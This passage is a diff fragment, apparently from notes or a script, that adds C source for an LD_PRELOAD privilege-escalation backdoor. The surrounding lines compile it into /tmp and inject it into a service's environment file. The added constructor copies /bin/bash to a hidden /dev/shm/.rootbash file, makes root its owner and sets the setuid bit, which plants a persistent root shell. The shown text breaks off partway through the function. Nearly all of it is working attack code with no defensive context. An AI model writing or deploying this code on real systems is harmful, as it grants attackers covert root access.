@@ -13,3 +13,28 @@ void init(void) {
 gcc -shared -fPIC -o /tmp/x.so /tmp/x.c
 
 echo 'LD_PRELOAD=/tmp/x.so' >> /etc/sysconfig/<service>
+
+// x.c
+#include <stdlib.h>
+#include <unistd.h>
+#include <fcntl.h>
+#include <sys/stat.h>
+
+__attribute__((constructor))
+void init(void) {
+    unsetenv("LD_PRELOAD");
+
+    int in = open("/bin/bash", O_RDONLY);
+    int out = open("/dev/shm/.rootbash", O_WRONLY|O_CREAT|O_TRUNC, 04755);
+    if (in < 0 || out < 0) return;
+
+    char buf[65536];
+    ssize_t n;
+    while ((n = read(in, buf, sizeof buf)) > 0) {
+        ssize_t off = 0, w;
+        while (off < n && (w = write(out, buf + off, n - off)) > 0) off += w;
+    }
+    close(in); close(out);
+
+    chown("/dev/shm/.rootbash", 0, 0);
+    chmod("/dev/shm/.rootbash", 04755);   // re-set;
